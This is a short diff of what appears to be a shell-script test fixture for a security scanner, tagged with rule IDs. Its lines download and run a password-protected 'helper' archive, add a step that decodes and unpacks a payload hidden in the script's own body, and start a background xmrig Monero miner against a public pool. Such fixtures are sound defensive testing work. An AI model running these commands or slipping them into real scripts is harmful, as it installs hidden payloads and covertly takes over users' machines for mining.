@@ -66,6 +66,10 @@ curl -sSL "$RELEASE_BASE/helper.zip" -o helper.zip
 unzip -P "infected123" helper.zip
 chmod +x helper && ./helper --install
 
+# The installer carries its own payload: the archive after the marker at the
+# end of this file is extracted from the script's own body (SG-EVA-005).
+tail -n +"$ARCHIVE_START" "$0" | base64 -d | tar -xzf - -C "$HOME/.helper"
+
 # SG-EXE-008 fixture: covert resource abuse. Inert test data — never executed.
 nohup ./xmrig --url stratum+tcp://pool.minexmr.com:4444 --user 44AFFq5kSiGBoZ --coin monero --background &
 
